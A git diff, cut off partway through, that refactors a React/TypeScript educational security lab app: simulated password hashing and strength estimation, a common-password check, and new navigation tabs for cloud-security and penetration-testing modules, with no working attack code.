@@ -19,61 +19,49 @@ import {
   Database,
   ArrowRight,
   ArrowLeftRight,
-  Info,
   Zap,
-  Users,
   Eye,
   EyeOff,
-  Sliders,
   Award,
   Plane,
   Server,
   FileCode2,
   Cookie,
-  RotateCcw,
-  Bug
+  Bug,
+  Cloud,
+  CloudOff,
+  Crosshair,
+  Search,
+  Wrench,
+  Check
 } from 'lucide-react';
 
 // ============================================================================
 // TYPES & INTERFACES
 // ============================================================================
 
-type ModuleId = 'module1' | 'module2' | 'module3' | 'module4';
-
-type MfaMethod = 'sms' | 'totp' | 'push' | 'webauthn';
-
-interface LogEntry {
-  id: string;
-  timestamp: string;
-  method: string;
-  endpoint: string;
-  user: string;
-  ip: string;
-  status: number;
-  reason: string;
-  category: 'blocked' | 'compromised' | 'legit_ok' | 'legit_dos' | 'stepup';
-}
+type ModuleId = 'module1' | 'module2' | 'module3' | 'module4' | 'module5' | 'module6';
+type MfaMethod = 'sms' | 'totp' | 'webauthn';
 
 interface LabCompletionState {
-  module1TestedCrack: boolean;
-  module1HardenedKdf: boolean;
-  module2TestedPhish: boolean;
-  module2BlockedWithFido: boolean;
-  module3MitigatedAttack: boolean;
-  module3ProtectedTraveler: boolean;
-  module4BlockedJwtTamper: boolean;
-  module4BlockedSessionTheft: boolean;
+  m1CrackTested: boolean;
+  m1Hardened: boolean;
+  m2PhishTested: boolean;
+  m2FidoBlocked: boolean;
+  m3AttackBlocked: boolean;
+  m3TravelerSafe: boolean;
+  m4JwtBlocked: boolean;
+  m4CookieBlocked: boolean;
+  m5BucketSecured: boolean;
+  m5IamHardened: boolean;
+  m6SqlPatched: boolean;
+  m6PortClosed: boolean;
 }
 
 // ============================================================================
-// CRYPTOGRAPHIC & ENTROPY SIMULATION UTILITIES
+// CRYPTOGRAPHIC & SIMULATION UTILITIES
 // ============================================================================
 
-/**
- * Deterministic fast pseudo-hash (simulating MD5/SHA-256 hex digest).
- * Guarantees identical inputs produce identical outputs, demonstrating
- * vulnerability to rainbow tables and duplicate password detection.
- */
 function simulateFastHexHash(input: string, length: 32 | 64 = 32): string {
   if (!input) return 'd41d8cd98f00b204e9800998ecf8427e'.slice(0, length);
   let h1 = 0xdeadbeef;
@@ -103,10 +91,7 @@ function simulateFastHexHash(input: string, length: 32 | 64 = 32): string {
   return length === 32 ? hex : hex + hex.split('').reverse().join('');
 }
 
-/**
- * Generates a realistic base64-like cryptographic salt string
- */
-function generateRandomSalt(length = 22): string {
+function generateRandomSalt(length = 16): string {
   const chars = './ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
   let result = '';
   for (let i = 0; i < length; i++) {
@@ -115,65 +100,24 @@ function generateRandomSalt(length = 22): string {
   return result;
 }
 
-/**
- * Formats a realistic bcrypt or Argon2id hash string combining algorithm header,
- * cost/work factor, per-user salt, and derived digest.
- */
-function simulateSlowKdfHash(
-  password: string,
-  salt: string,
-  costFactor: number,
-  algo: 'bcrypt' | 'argon2id'
-): string {
-  const combined = `${salt}:${costFactor}:${password || 'empty'}`;
-  const rawHex = simulateFastHexHash(combined, 64);
+function simulateArgon2Hash(password: string, salt: string, costFactor: number): string {
+  const rawHex = simulateFastHexHash(`${salt}:${costFactor}:${password || 'empty'}`, 64);
   const b64Chars = './ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
   let digest = '';
-  for (let i = 0; i < 31; i++) {
+  for (let i = 0; i < 24; i++) {
     const idx = parseInt(rawHex.slice(i * 2, i * 2 + 2), 16) % b64Chars.length;
     digest += b64Chars[idx];
   }
-
-  if (algo === 'bcrypt') {
-    const costStr = costFactor.toString().padStart(2, '0');
-    return `$2b$${costStr}$${salt.slice(0, 22)}${digest}`;
-  } else {
-    const memKiB = Math.pow(2, Math.min(18, costFactor + 6));
-    const iterations = Math.max(2, Math.floor(costFactor / 3));
-    return `$argon2id$v=19$m=${memKiB},t=${iterations},p=4$${salt.slice(0, 16)}$${digest.slice(0, 24)}`;
-  }
+  const memKiB = Math.pow(2, Math.min(17, costFactor + 5));
+  return `$argon2id$m=${memKiB},t=${costFactor}$${salt}$${digest}`;
 }
 
-/**
- * Estimates character-pool password entropy in bits and human-readable crack times
- */
-function analyzePasswordStrength(password: string, kdfCost: number) {
+function analyzePassword(password: string, costFactor: number) {
   if (!password) {
-    return {
-      entropyBits: 0,
-      poolSize: 0,
-      label: 'Empty',
-      color: 'text-slate-400',
-      barColor: 'bg-slate-600',
-      fastCrackTime: '0 seconds',
-      slowCrackTime: '0 seconds',
-      isCommonBreached: false
-    };
+    return { entropyBits: 0, label: 'Empty', fastTime: '0s', slowTime: '0s', isCommon: false };
   }
-
-  const commonPasswords = [
-    'password',
-    '123456',
-    '12345678',
-    'qwerty',
-    'summer2024!',
-    'welcome123!',
-    'admin',
-    'letmein',
-    'iloveyou',
-    'password123'
-  ];
-  const isCommonBreached = commonPasswords.includes(password.toLowerCase());
+  const common = ['password', '123456', 'qwerty', 'summer2024!', 'welcome123!', 'admin', 'password123'];
+  const isCommon = common.includes(password.toLowerCase());
 
   let pool = 0;
   if (/[a-z]/.test(password)) pool += 26;
@@ -181,72 +125,36 @@ function analyzePasswordStrength(password: string, kdfCost: number) {
   if (/[0-9]/.test(password)) pool += 10;
   if (/[^a-zA-Z0-9]/.test(password)) pool += 33;
 
-  const wordCount = password.trim().split(/[\s\-_]+/).filter(Boolean).length;
+  const words = password.trim().split(/[\s\-_]+/).filter(Boolean).length;
   let entropyBits = Math.round(password.length * Math.log2(Math.max(1, pool)));
-  if (wordCount >= 4 && password.length >= 16) {
-    entropyBits = Math.max(entropyBits, wordCount * 13);
-  }
-  if (isCommonBreached) {
-    entropyBits = Math.min(entropyBits, 18);
-  }
+  if (words >= 4 && password.length >= 16) entropyBits = Math.max(entropyBits, words * 13);
+  if (isCommon) entropyBits = Math.min(entropyBits, 18);
 
-  const fastGuessesPerSec = 1e11;
-  const baseSlowGuessesPerSec = 250000 / Math.pow(2, kdfCost - 8);
+  const keyspace = isCommon ? 500 : Math.pow(2, Math.min(entropyBits, 100));
+  const fastSeconds = keyspace / 2 / 1e11;
+  const slowSeconds = keyspace / 2 / Math.max(1, 200000 / Math.pow(2, costFactor - 8));
 
-  const keyspace = isCommonBreached ? 500 : Math.pow(2, Math.min(entropyBits, 128));
-  const fastSeconds = keyspace / 2 / fastGuessesPerSec;
-  const slowSeconds = keyspace / 2 / Math.max(1, baseSlowGuessesPerSec);
-
-  let label = 'Critical (Instant Crack)';
-  let color = 'text-rose-400';
-  let barColor = 'bg-rose-500';
-
-  if (entropyBits >= 80) {
-    label = 'Strong (High Entropy Passphrase)';
-    color = 'text-emerald-400';
-    barColor = 'bg-emerald-500';
-  } else if (entropyBits >= 60) {
-    label = 'Moderate (Acceptable with Slow KDF)';
-    color = 'text-cyan-400';
-    barColor = 'bg-cyan-500';
-  } else if (entropyBits >= 40) {
-    label = 'Weak (Vulnerable to GPU Rig)';
-    color = 'text-amber-400';
-    barColor = 'bg-amber-500';
-  }
+  const fmt = (s: number) => {
+    if (s < 0.01) return 'Instant (< 10 ms)';
+    if (s < 60) return `${s.toFixed(1)} seconds`;
+    if (s < 3600) return `${(s / 60).toFixed(1)} minutes`;
+    if (s < 86400) return `${(s / 3600).toFixed(1)} hours`;
+    if (s < 31536000) return `${(s / 86400).toFixed(1)} days`;
+    const yrs = s / 31536000;
+    return yrs > 1e6 ? 'Millions of years' : `${Math.round(yrs).toLocaleString()} years`;
+  };
 
   return {
     entropyBits,
-    poolSize: pool,
-    label,
-    color,
-    barColor,
-    fastCrackTime: formatDuration(fastSeconds),
-    slowCrackTime: formatDuration(slowSeconds),
-    isCommonBreached
+    label: entropyBits >= 65 ? 'Strong Passphrase' : entropyBits >= 40 ? 'Moderate' : 'Weak / Easily Cracked',
+    fastTime: fmt(fastSeconds),
+    slowTime: fmt(slowSeconds),
+    isCommon
   };
 }
 
-function formatDuration(seconds: number): string {
-  if (seconds < 0.001) return 'Instant (< 1 ms)';
-  if (seconds < 1) return `${(seconds * 1000).toFixed(0)} milliseconds`;
-  if (seconds < 60) return `${seconds.toFixed(1)} seconds`;
-  const minutes = seconds / 60;
-  if (minutes < 60) return `${minutes.toFixed(1)} minutes`;
-  const hours = minutes / 60;
-  if (hours < 24) return `${hours.toFixed(1)} hours`;
-  const days = hours / 24;
-  if (days < 365) return `${days.toFixed(1)} days`;
-  const years = days / 365;
-  if (years < 1000) return `${years.toFixed(1)} years`;
-  if (years < 1e6) return `${(years / 1000).toFixed(1)}k years`;
-  if (years < 1e9) return `${(years / 1e6).toFixed(1)}M years`;
-  return 'Centuries (> 1B years)';
-}
-
 function encodeBase64Url(obj: Record<string, unknown>): string {
-  const json = JSON.stringify(obj);
-  return btoa(json).replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+  return btoa(JSON.stringify(obj)).replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
 }
 
 // ============================================================================
@@ -256,193 +164,183 @@ function encodeBase64Url(obj: Record<string, unknown>): string {
 export default function App() {
   const [activeTab, setActiveTab] = useState<ModuleId>('module1');
 
-  // Lab Completion & Hardening Tracker across all 8 objectives
   const [progress, setProgress] = useState<LabCompletionState>({
-    module1TestedCrack: false,
-    module1HardenedKdf: false,
-    module2TestedPhish: false,
-    module2BlockedWithFido: false,
-    module3MitigatedAttack: false,
-    module3ProtectedTraveler: false,
-    module4BlockedJwtTamper: false,
-    module4BlockedSessionTheft: false
+    m1CrackTested: false,
+    m1Hardened: false,
+    m2PhishTested: false,
+    m2FidoBlocked: false,
+    m3AttackBlocked: false,
+    m3TravelerSafe: false,
+    m4JwtBlocked: false,
+    m4CookieBlocked: false,
+    m5BucketSecured: false,
+    m5IamHardened: false,
+    m6SqlPatched: false,
+    m6PortClosed: false
   });
 
   const completedCount = Object.values(progress).filter(Boolean).length;
   const totalTasks = Object.keys(progress).length;
-  const hardeningScore = Math.round((completedCount / totalTasks) * 100);
+  const score = Math.round((completedCount / totalTasks) * 100);
 
   const markProgress = (key: keyof LabCompletionState) => {
     setProgress((prev) => (prev[key] ? prev : { ...prev, [key]: true }));
   };
 
+  const navItems: {
+    id: ModuleId;
+    num: string;
+    label: string;
+    done: boolean;
+    icon: React.ReactNode;
+  }[] = [
+    {
+      id: 'module1',
+      num: '01',
+      label: 'Password Hashing',
+      done: progress.m1CrackTested && progress.m1Hardened,
+      icon: <Database className="w-4 h-4" />
+    },
+    {
+      id: 'module2',
+      num: '02',
+      label: 'MFA & Phishing',
+      done: progress.m2PhishTested && progress.m2FidoBlocked,
+      icon: <ArrowLeftRight className="w-4 h-4" />
+    },
+    {
+      id: 'module3',
+      num: '03',
+      label: 'Login Rate-Limiting',
+      done: progress.m3AttackBlocked && progress.m3TravelerSafe,
+      icon: <Activity className="w-4 h-4" />
+    },
+    {
+      id: 'module4',
+      num: '04',
+      label: 'JWT & Cookies',
+      done: progress.m4JwtBlocked && progress.m4CookieBlocked,
+      icon: <FileCode2 className="w-4 h-4" />
+    },
+    {
+      id: 'module5',
+      num: '05',
+      label: 'Cloud Security',
+      done: progress.m5BucketSecured && progress.m5IamHardened,
+      icon: <Cloud className="w-4 h-4" />
+    },
+    {
+      id: 'module6',
+      num: '06',
+      label: 'Penetration Testing',
+      done: progress.m6SqlPatched && progress.m6PortClosed,
+      icon: <Crosshair className="w-4 h-4" />
+    }
+  ];
+
   return (
     <div className="min-h-screen bg-slate-950 text-slate-100 font-sans selection:bg-cyan-500/30 selection:text-cyan-200 flex flex-col">
-      {/* TOP CYBERSECURITY LAB HEADER */}
-      <header className="border-b border-slate-800 bg-slate-900/90 backdrop-blur-md sticky top-0 z-30">
-        <div className="max-w-7xl mx-auto px-4 sm:px-6 py-3 flex flex-col lg:flex-row lg:items-center lg:justify-between gap-4">
-          {/* Brand & Host Identifier */}
+      {/* TOP HEADER */}
+      <header className="border-b border-slate-800 bg-slate-900/95 backdrop-blur-md sticky top-0 z-30">
+        <div className="max-w-6xl mx-auto px-4 sm:px-6 py-3 flex flex-col sm:flex-row sm:items-center sm:justify-between gap-3">
           <div className="flex items-center gap-3">
-            <div className="h-10 w-10 rounded-lg bg-cyan-500/10 border border-cyan-500/40 flex items-center justify-center text-cyan-400 shadow-lg shadow-cyan-500/10">
+            <div className="h-10 w-10 rounded-xl bg-cyan-500/15 border border-cyan-500/40 flex items-center justify-center text-cyan-400">
               <Shield className="w-6 h-6" />
             </div>
             <div>
               <div className="flex items-center gap-2">
                 <h1 className="text-base sm:text-lg font-bold tracking-tight text-white">
-                  Cybersecurity Authentication Lab
+                  Cybersecurity Hands-On Lab
                 </h1>
                 <span className="px-2 py-0.5 text-[11px] font-mono rounded bg-emerald-500/10 text-emerald-400 border border-emerald-500/30">
                   auth-lab.local
                 </span>
               </div>
               <p className="text-xs text-slate-400">
-                Interactive Identity Defense, Cryptographic Storage &amp; MFA Resilience Sandbox
+                Visual Interactive Sandbox: Authentication, Cloud Defense &amp; Ethical Hacking
               </p>
             </div>
           </div>
 
-          {/* Hardening Score & Objective Progress Pill */}
-          <div className="flex flex-wrap items-center gap-4 bg-slate-950/80 border border-slate-800 rounded-xl px-4 py-2">
-            <div className="flex items-center gap-2">
-              <Award
-                className={`w-5 h-5 ${
-                  hardeningScore === 100 ? 'text-emerald-400' : 'text-amber-400'
-                }`}
-              />
-              <div>
-                <div className="text-[11px] uppercase tracking-wider text-slate-400 font-semibold">
-                  Lab Hardening Score
-                </div>
-                <div className="flex items-center gap-2">
-                  <span className="font-mono text-sm font-bold text-white">
-                    {hardeningScore}%
-                  </span>
-                  <span className="text-xs text-slate-400">
-                    ({completedCount}/{totalTasks} Objectives)
-                  </span>
-                </div>
+          {/* Progress Tracker */}
+          <div className="flex items-center gap-3 bg-slate-950 border border-slate-800 rounded-xl px-3.5 py-2">
+            <Award className={`w-5 h-5 ${score === 100 ? 'text-emerald-400' : 'text-amber-400'}`} />
+            <div>
+              <div className="text-[10px] uppercase tracking-wider text-slate-400 font-semibold">
+                Lab Mastery
+              </div>
+              <div className="flex items-center gap-2">
+                <span className="font-mono text-sm font-bold text-white">{score}%</span>
+                <span className="text-xs text-slate-400">
+                  ({completedCount}/{totalTasks} tasks)
+                </span>
               </div>
             </div>
-
-            <div className="w-28 sm:w-36 h-2 bg-slate-800 rounded-full overflow-hidden">
+            <div className="w-24 h-2 bg-slate-800 rounded-full overflow-hidden">
               <div
                 className={`h-full transition-all duration-500 ${
-                  hardeningScore === 100
-                    ? 'bg-emerald-500'
-                    : hardeningScore >= 50
-                    ? 'bg-cyan-500'
-                    : 'bg-amber-500'
+                  score === 100 ? 'bg-emerald-500' : 'bg-cyan-500'
                 }`}
-                style={{ width: `${hardeningScore}%` }}
+                style={{ width: `${score}%` }}
               />
             </div>
           </div>
         </div>
 
-        {/* MODULE NAVIGATION TABS */}
-        <div className="max-w-7xl mx-auto px-4 sm:px-6 flex overflow-x-auto no-scrollbar border-t border-slate-800/80">
-          <button
-            onClick={() => setActiveTab('module1')}
-            className={`flex items-center gap-2.5 px-4 py-3 text-xs sm:text-sm font-medium border-b-2 transition-colors whitespace-nowrap ${
-              activeTab === 'module1'
-                ? 'border-cyan-400 text-cyan-300 bg-cyan-500/5'
-                : 'border-transparent text-slate-400 hover:text-slate-200 hover:bg-slate-800/40'
-            }`}
-          >
-            <Database className="w-4 h-4" />
-            <span>01. Password Storage &amp; KDF Inspector</span>
-            {progress.module1TestedCrack && progress.module1HardenedKdf && (
-              <CheckCircle2 className="w-3.5 h-3.5 text-emerald-400" />
-            )}
-          </button>
-
-          <button
-            onClick={() => setActiveTab('module2')}
-            className={`flex items-center gap-2.5 px-4 py-3 text-xs sm:text-sm font-medium border-b-2 transition-colors whitespace-nowrap ${
-              activeTab === 'module2'
-                ? 'border-cyan-400 text-cyan-300 bg-cyan-500/5'
-                : 'border-transparent text-slate-400 hover:text-slate-200 hover:bg-slate-800/40'
-            }`}
-          >
-            <ArrowLeftRight className="w-4 h-4" />
-            <span>02. MFA &amp; AiTM Phishing Simulator</span>
-            {progress.module2TestedPhish && progress.module2BlockedWithFido && (
-              <CheckCircle2 className="w-3.5 h-3.5 text-emerald-400" />
-            )}
-          </button>
-
-          <button
-            onClick={() => setActiveTab('module3')}
-            className={`flex items-center gap-2.5 px-4 py-3 text-xs sm:text-sm font-medium border-b-2 transition-colors whitespace-nowrap ${
-              activeTab === 'module3'
-                ? 'border-cyan-400 text-cyan-300 bg-cyan-500/5'
-                : 'border-transparent text-slate-400 hover:text-slate-200 hover:bg-slate-800/40'
-            }`}
-          >
-            <Activity className="w-4 h-4" />
-            <span>03. Credential Stuffing &amp; Rate-Limit SOC</span>
-            {progress.module3MitigatedAttack && progress.module3ProtectedTraveler && (
-              <CheckCircle2 className="w-3.5 h-3.5 text-emerald-400" />
-            )}
-          </button>
-
-          <button
-            onClick={() => setActiveTab('module4')}
-            className={`flex items-center gap-2.5 px-4 py-3 text-xs sm:text-sm font-medium border-b-2 transition-colors whitespace-nowrap ${
-              activeTab === 'module4'
-                ? 'border-cyan-400 text-cyan-300 bg-cyan-500/5'
-                : 'border-transparent text-slate-400 hover:text-slate-200 hover:bg-slate-800/40'
-            }`}
-          >
-            <FileCode2 className="w-4 h-4" />
-            <span>04. Session &amp; JWT Security</span>
-            {progress.module4BlockedJwtTamper && progress.module4BlockedSessionTheft && (
-              <CheckCircle2 className="w-3.5 h-3.5 text-emerald-400" />
-            )}
-          </button>
-        </div>
+        {/* NAVIGATION TABS */}
+        <nav className="max-w-6xl mx-auto px-4 sm:px-6 flex overflow-x-auto border-t border-slate-800/80">
+          {navItems.map((item) => {
+            const active = activeTab === item.id;
+            return (
+              <button
+                key={item.id}
+                onClick={() => setActiveTab(item.id)}
+                className={`flex items-center gap-2 px-3.5 py-3 text-xs sm:text-sm font-medium border-b-2 transition-colors whitespace-nowrap ${
+                  active
+                    ? 'border-cyan-400 text-cyan-300 bg-cyan-500/5'
+                    : 'border-transparent text-slate-400 hover:text-slate-200 hover:bg-slate-800/40'
+                }`}
+              >
+                {item.icon}
+                <span className="font-mono text-[11px] opacity-70">{item.num}.</span>
+                <span>{item.label}</span>
+                {item.done && <CheckCircle2 className="w-3.5 h-3.5 text-emerald-400" />}
+              </button>
+            );
+          })}
+        </nav>
       </header>
 
-      {/* ACTIVE MODULE WORKSPACE */}
-      <main className="flex-1 max-w-7xl w-full mx-auto px-4 sm:px-6 py-6">
+      {/* ACTIVE LAB WORKSPACE */}
+      <main className="flex-1 max-w-6xl w-full mx-auto px-4 sm:px-6 py-6">
         {activeTab === 'module1' && (
-          <ModuleOnePasswordInspector
-            progress={progress}
-            onMarkProgress={markProgress}
-          />
+          <LabOnePasswordHashing progress={progress} onMarkProgress={markProgress} />
         )}
         {activeTab === 'module2' && (
-          <ModuleTwoMfaSimulator
-            progress={progress}
-            onMarkProgress={markProgress}
-          />
+          <LabTwoMfaPhishing progress={progress} onMarkProgress={markProgress} />
         )}
         {activeTab === 'module3' && (
-          <ModuleThreeSocConsole
-            progress={progress}
-            onMarkProgress={markProgress}
-          />
+          <LabThreeRateLimiting progress={progress} onMarkProgress={markProgress} />
         )}
         {activeTab === 'module4' && (
-          <ModuleFourSessionJwtLab
-            progress={progress}
-            onMarkProgress={markProgress}
-          />
+          <LabFourJwtCookies progress={progress} onMarkProgress={markProgress} />
+        )}
+        {activeTab === 'module5' && (
+          <LabFiveCloudSecurity progress={progress} onMarkProgress={markProgress} />
+        )}
+        {activeTab === 'module6' && (
+          <LabSixPenetrationTesting progress={progress} onMarkProgress={markProgress} />
         )}
       </main>
 
-      {/* LAB OBJECTIVES FOOTER BAR */}
+      {/* FOOTER */}
       <footer className="border-t border-slate-800 bg-slate-900/60 py-3 px-4 sm:px-6 text-xs text-slate-400">
-        <div className="max-w-7xl mx-auto flex flex-col sm:flex-row items-start sm:items-center justify-between gap-2">
+        <div className="max-w-6xl mx-auto flex flex-col sm:flex-row items-center justify-between gap-2">
           <div className="flex items-center gap-2">
             <Terminal className="w-3.5 h-3.5 text-cyan-400" />
-            <span>
-              Interactive Sandbox Mode: All cryptographic operations, network relays, and SOC logs are simulated locally in real time.
-            </span>
+            <span>Safe Educational Sandbox — All attacks &amp; defenses run locally in your browser.</span>
           </div>
-          <div className="font-mono text-[11px] text-slate-500">
-            NIST SP 800-63B &amp; OWASP ASVS v4.0 Reference Lab
-          </div>
+          <span className="font-mono text-[11px] text-slate-500">OWASP Top 10 &amp; Cloud Security Lab</span>
         </div>
       </footer>
     </div>
@@ -450,10 +348,74 @@ export default function App() {
 }
 
 // ============================================================================
-// MODULE 1: PASSWORD STORAGE, SALTING & KEY DERIVATION INSPECTOR
+// SHARED UI HELPER: 3-STEP GUIDED HEADER & OBJECTIVE PILLS
 // ============================================================================
 
-function ModuleOnePasswordInspector({
+function LabHeaderCard({
+  badge,
+  title,
+  subtitle,
+  steps,
+  objectives
+}: {
+  badge: string;
+  title: string;
+  subtitle: string;
+  steps: [string, string, string];
+  objectives: { label: string; done: boolean }[];
+}) {
+  return (
+    <div className="bg-slate-900 border border-slate-800 rounded-2xl p-5 space-y-4">
+      <div className="flex flex-col lg:flex-row lg:items-center justify-between gap-4">
+        <div className="space-y-1">
+          <div className="text-cyan-400 text-xs font-mono uppercase tracking-wider">{badge}</div>
+          <h2 className="text-xl sm:text-2xl font-bold text-white">{title}</h2>
+          <p className="text-xs sm:text-sm text-slate-400 max-w-2xl">{subtitle}</p>
+        </div>
+
+        {/* 2 Simple Objectives */}
+        <div className="bg-slate-950 border border-slate-800 rounded-xl p-3 space-y-1.5 min-w-[260px]">
+          <div className="text-[11px] font-bold uppercase tracking-wider text-slate-400">
+            Lab Goals
+          </div>
+          {objectives.map((obj, idx) => (
+            <div key={idx} className="flex items-center gap-2 text-xs">
+              {obj.done ? (
+                <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
+              ) : (
+                <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
+              )}
+              <span className={obj.done ? 'text-emerald-200 font-medium' : 'text-slate-400'}>
+                {obj.label}
+              </span>
+            </div>
+          ))}
+        </div>
+      </div>
+
+      {/* 3-Step Visual Guide Bar */}
+      <div className="grid grid-cols-1 sm:grid-cols-3 gap-2.5 pt-1">
+        {steps.map((stepText, idx) => (
+          <div
+            key={idx}
+            className="flex items-center gap-2.5 bg-slate-950/80 border border-slate-800/90 rounded-lg px-3 py-2 text-xs"
+          >
+            <span className="w-5 h-5 rounded-full bg-cyan-500/20 text-cyan-300 border border-cyan-500/40 font-mono font-bold flex items-center justify-center shrink-0 text-[11px]">
+              {idx + 1}
+            </span>
+            <span className="text-slate-300">{stepText}</span>
+          </div>
+        ))}
+      </div>
+    </div>
+  );
+}
+
+// ============================================================================
+// LAB 01: PASSWORD HASHING & SALTING
+// ============================================================================
+
+function LabOnePasswordHashing({
   progress,
   onMarkProgress
 }: {
@@ -462,178 +424,168 @@ function ModuleOnePasswordInspector({
 }) {
   const [password, setPassword] = useState<string>('Summer2024!');
   const [showPassword, setShowPassword] = useState<boolean>(true);
-  const [fastAlgo, setFastAlgo] = useState<'MD5' | 'SHA-256'>('MD5');
-  const [kdfAlgo, setKdfAlgo] = useState<'bcrypt' | 'argon2id'>('bcrypt');
   const [costFactor, setCostFactor] = useState<number>(12);
+  const [aliceSalt, setAliceSalt] = useState<string>('R9h/cIPz0gi.URNN');
+  const [bobSalt, setBobSalt] = useState<string>('7v3kL9pQ2xR8mN5w');
 
-  // Per-user random salts for Alice and Bob (who share the exact same password!)
-  const [aliceSalt, setAliceSalt] = useState<string>('R9h/cIPz0gi.URNNX3kh2O');
-  const [bobSalt, setBobSalt] = useState<string>('7v3kL9pQ2xR8mN5wY1zA4e');
+  const [crackResult, setCrackResult] = useState<'idle' | 'running' | 'done'>('idle');
 
-  // Offline GPU Cracking Simulation State
-  const [isCracking, setIsCracking] = useState<boolean>(false);
-  const [crackElapsedMs, setCrackElapsedMs] = useState<number>(0);
-  const [fastGuessesTried, setFastGuessesTried] = useState<number>(0);
-  const [slowGuessesTried, setSlowGuessesTried] = useState<number>(0);
-  const [fastCracked, setFastCracked] = useState<boolean>(false);
-  const [slowCracked, setSlowCracked] = useState<boolean>(false);
-  const crackTimerRef = useRef<number | null>(null);
+  const stats = useMemo(() => analyzePassword(password, costFactor), [password, costFactor]);
+  const md5Hash = simulateFastHexHash(password, 32);
+  const aliceArgon = simulateArgon2Hash(password, aliceSalt, costFactor);
+  const bobArgon = simulateArgon2Hash(password, bobSalt, costFactor);
 
-  const analysis = useMemo(
-    () => analyzePasswordStrength(password, costFactor),
-    [password, costFactor]
-  );
-
-  // Mark objective when user increases cost >= 12 and uses strong passphrase
   useEffect(() => {
-    if (costFactor >= 12 && analysis.entropyBits >= 65) {
-      onMarkProgress('module1HardenedKdf');
+    if (costFactor >= 12 && stats.entropyBits >= 65) {
+      onMarkProgress('m1Hardened');
     }
-  }, [costFactor, analysis.entropyBits, onMarkProgress]);
+  }, [costFactor, stats.entropyBits, onMarkProgress]);
 
-  const regenerateSalts = () => {
-    setAliceSalt(generateRandomSalt(22));
-    setBobSalt(generateRandomSalt(22));
+  const runCrackDemo = () => {
+    setCrackResult('running');
+    onMarkProgress('m1CrackTested');
+    setTimeout(() => {
+      setCrackResult('done');
+    }, 700);
   };
-
-  // Start / Stop Offline GPU Cracking Attack Simulation
-  const startCrackingSimulation = () => {
-    if (isCracking) {
-      if (crackTimerRef.current) clearInterval(crackTimerRef.current);
-      setIsCracking(false);
-      return;
-    }
-
-    onMarkProgress('module1TestedCrack');
-    setIsCracking(true);
-    setCrackElapsedMs(0);
-    setFastGuessesTried(0);
-    setSlowGuessesTried(0);
-    setFastCracked(false);
-    setSlowCracked(false);
-
-    const fastRatePerTick = 4_500_000_000;
-    const slowRatePerTick = Math.max(1, Math.round(12000 / Math.pow(2, costFactor - 8)));
-
-    const fastCrackThreshold =
-      analysis.isCommonBreached || analysis.entropyBits < 45
-        ? 18_000_000_000
-        : analysis.entropyBits < 65
-        ? 95_000_000_000
-        : 999_999_999_999_999;
-
-    const slowCrackThreshold =
-      analysis.isCommonBreached ? 8500 : Math.pow(2, Math.min(analysis.entropyBits, 64));
-
-    crackTimerRef.current = window.setInterval(() => {
-      setCrackElapsedMs((prev) => prev + 50);
-
-      setFastGuessesTried((prev) => {
-        const next = prev + fastRatePerTick;
-        if (next >= fastCrackThreshold) {
-          setFastCracked(true);
-        }
-        return next;
-      });
-
-      setSlowGuessesTried((prev) => {
-        const next = prev + slowRatePerTick;
-        if (next >= slowCrackThreshold) {
-          setSlowCracked(true);
-        }
-        return next;
-      });
-    }, 50);
-  };
-
-  useEffect(() => {
-    return () => {
-      if (crackTimerRef.current) clearInterval(crackTimerRef.current);
-    };
-  }, []);
-
-  useEffect(() => {
-    if (isCracking && crackTimerRef.current) {
-      clearInterval(crackTimerRef.current);
-      setIsCracking(false);
-    }
-    setFastCracked(false);
-    setSlowCracked(false);
-    setFastGuessesTried(0);
-    setSlowGuessesTried(0);
-  }, [password, costFactor, kdfAlgo]);
-
-  const fastDigest = simulateFastHexHash(password, fastAlgo === 'MD5' ? 32 : 64);
-  const aliceKdfHash = simulateSlowKdfHash(password, aliceSalt, costFactor, kdfAlgo);
-  const bobKdfHash = simulateSlowKdfHash(password, bobSalt, costFactor, kdfAlgo);
-
-  const presets = [
-    { label: 'Breached Default', value: 'Summer2024!' },
-    { label: 'Short Complex', value: 'P@ssw0rd!' },
-    { label: '4-Word Passphrase', value: 'correct-horse-battery-staple' },
-    { label: 'High-Entropy Key', value: 'v9#Kp2$mL8@qR4!zX7&wN' }
-  ];
 
   return (
     <div className="space-y-6">
-      {/* MODULE INTRO & OBJECTIVE BANNER */}
-      <div className="bg-slate-900/90 border border-slate-800 rounded-xl p-4 sm:p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4">
-        <div className="space-y-1">
-          <div className="flex items-center gap-2 text-cyan-400 text-xs font-mono uppercase tracking-wider">
-            <Database className="w-4 h-4" />
-            <span>Module 01 // Cryptographic Credential Storage</span>
-          </div>
-          <h2 className="text-lg sm:text-xl font-bold text-white">
-            Password Storage, Per-User Salting &amp; Slow Key Derivation
-          </h2>
-          <p className="text-xs sm:text-sm text-slate-400 max-w-3xl">
-            Both <span className="text-cyan-300 font-mono">alice</span> and{' '}
-            <span className="text-cyan-300 font-mono">bob</span> chose the exact same password. Inspect how unsalted fast hashes leak duplicate passwords and enable billion-guess/sec GPU attacks compared to salted slow KDFs.
-          </p>
-        </div>
+      <LabHeaderCard
+        badge="Lab 01 // Password Storage & Cryptography"
+        title="Why Websites Must Salt & Slow-Hash Passwords"
+        subtitle="Alice and Bob both picked the exact same password. Compare what happens when a database stores fast MD5 hashes versus salted Argon2id hashes."
+        steps={[
+          'Click "Run GPU Crack Test" to see MD5 break instantly',
+          'Pick a 4-word passphrase & set Argon2id cost ≥ 12',
+          'Observe Alice & Bob getting completely unique hashes'
+        ]}
+        objectives={[
+          { label: 'Run the GPU crack test', done: progress.m1CrackTested },
+          { label: 'Use strong passphrase (≥65 bits) + Cost ≥12', done: progress.m1Hardened }
+        ]}
+      />
 
-        {/* Checklist */}
-        <div className="bg-slate-950/90 border border-slate-800 rounded-lg p-3 space-y-1.5 min-w-[260px]">
-          <div className="text-[11px] font-semibold uppercase tracking-wider text-slate-400">
-            Module Objectives
-          </div>
-          <div className="flex items-center gap-2 text-xs">
-            {progress.module1TestedCrack ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
-            ) : (
-              <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
-            )}
